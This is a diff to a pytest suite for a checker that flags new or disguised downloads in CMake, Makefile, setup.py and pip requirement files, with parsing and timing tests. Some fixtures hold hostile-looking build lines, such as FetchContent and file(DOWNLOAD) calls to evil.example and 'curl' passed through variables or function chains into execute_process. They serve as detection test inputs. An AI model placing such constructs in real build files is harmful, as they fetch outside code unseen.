@@ -6,6 +6,7 @@ the lists a manifest reads, and CMake commands behind brackets, variables, funct
 from __future__ import annotations
 
 import subprocess
+import time
 from types import SimpleNamespace
 
 import pytest
@@ -13,7 +14,9 @@ import pytest
 from asmh.core.api import ValidationError
 from asmh.sched.integration import worker as W
 from asmh.sched.integration.githost import GitHost
+from asmh.security import outside_code as OC
 from asmh.security.api import candidate_outside_code
+from asmh.security.outside_code import Entry, new_outside_code
 
 SHA = "1" * 40
 IMPORT = """set(dep_root "${top_SOURCE_DIR}/.cache")
@@ -146,6 +149,8 @@ def test_a_repository_that_already_downloads_keeps_changing_everything_else(repo
     ({"tools/more.txt": "FetchContent_Declare(evil URL https://evil.example/x)", "CMakePresets.json": '{"toolchainFile": "${sourceDir}/tools/more.txt"}'}, "evil.example"),
     ({"cmake/x.cmake": "file(DOWNLOAD https://evil.example/x"}, "cannot be read"),
     ({"cmake/x.cmake": 'set(A "never closed)'}, "cannot be read"),
+    ({"cmake/x.cmake": "set(A [==[ never closed ]=])"}, "'[==[' is never closed"), ({"cmake/x.cmake": "#[[ never closed\nset(A b)"}, "never closed"),
+    ({"cmake/x.cmake": "list(APPEND " + "a " * 20 + "T curl)\nexecute_process(COMMAND ${T} evil.example/x)"}, "COMMAND ${T}"),
     ({"cmake/x.cmake": "# x\n" * 300_000}, "cannot be read"),
 ])
 def test_a_new_or_changed_download_of_a_cmake_build_is_named(repo, change, said):
@@ -246,3 +251,38 @@ def test_the_merge_check_refuses_what_is_found_and_what_cannot_be_read(repo, mon
         raise ValidationError("object is not a readable blob")
     host.blobs = unreadable
     assert undeclared(host)[0].code == W.CHECK_ERROR if hasattr(undeclared(host)[0], "code") else "fail closed" in str(undeclared(host))
+
+
+# ------------------------------------------------------------------------------------------------ FR-11-3: time
+MB = 1_000_000
+_LONG = {   # a file that is all one word (or one statement) of what a search looks for, at the size the check still reads
+    "git": ("CMakeLists.txt", 'add_custom_target(x COMMAND "%s")', "git "), "pip": ("CMakeLists.txt", 'add_custom_target(x COMMAND "%s")', "pip "),
+    "verb": ("CMakeLists.txt", 'add_custom_target(x COMMAND "%s")', "clone install "), "bracket": ("CMakeLists.txt", "set(X %s)", "[[ "),
+    "bracket=": ("CMakeLists.txt", "set(X %s)", "[=[ ]] "), "comment": ("CMakeLists.txt", "%s", "#[[ \n"), "list": ("CMakeLists.txt", "list(APPEND X %s)", "a.c "),
+    "loads": ("CMakeLists.txt", "set_property(CMAKE_%s- x)", "INCLUDE"), "loads2": ("CMakeLists.txt", "list(APPEND X %s)", "CMAKE_INCLUDE_X "),
+    "make": ("Makefile", "%s", "pip "), "make -r": ("Makefile", "pip%s", " -r"), "setup.py": ("setup.py", "%s", "pip '"), "lines": ("requirements.txt", "%s", "\n"),
+    "preset": ("CMakePresets.json", "%s}", '"toolchainFile":{'), "preset2": ("CMakePresets.json", '"CMAKE_%s', "INCLUDE")}
+
+
+@pytest.mark.parametrize("what", [*_LONG, "functions", "variables"])
+def test_no_file_of_a_candidate_holds_the_plane(what):
+    """Each took minutes to hours (the time grew with the square of the size), and nothing else of the plane runs meanwhile."""
+    if what in _LONG:
+        path, form, word = _LONG[what]
+        text = form % (word * (MB // len(word)))[:MB]
+    else:
+        path, n = "CMakeLists.txt", 15_000
+        text = "".join(f"function(f{i} x)\nf{i + 1}(${{x}})\nendfunction()\n" for i in range(n)) + f"function(f{n} x)\nexecute_process(COMMAND ${{x}})\nendfunction()\nf0(curl x)\n" \
+            if what == "functions" else "cpmaddpackage(${V0})\n" + "".join(f"set(V{i} ${{V{i + 1}}})\n" for i in reversed(range(2 * n)))
+    files = {path: text.encode(), "CMakeLists.txt": text.encode() if path == "CMakeLists.txt" else b""}
+    start = time.process_time()
+    got = new_outside_code({}, {p: Entry("100644", p) for p in files}, lambda oids: {o: files[o] for o in oids})
+    assert time.process_time() - start < 20
+    assert bool(got) == (what in ("bracket", "bracket=", "comment", "lines", "functions", "variables")), got[:2]
+
+
+@pytest.mark.parametrize("text, names", [
+    ("RUN pip install -r a.txt -c 'b.txt' && x", ["a.txt", "b.txt"]), ("x -r a.txt\npip install y\n -r b.txt", []), ("python3 -m pip3 install\n-r a.txt -r b.txt", ["a.txt"]),
+    ("pip install --requirement=a.txt; pip install -r\nb.txt -r c.txt", ["a.txt", "b.txt"])])
+def test_the_lists_a_line_gives_to_pip(text, names):
+    assert list(OC._pip_lists(text)) == names
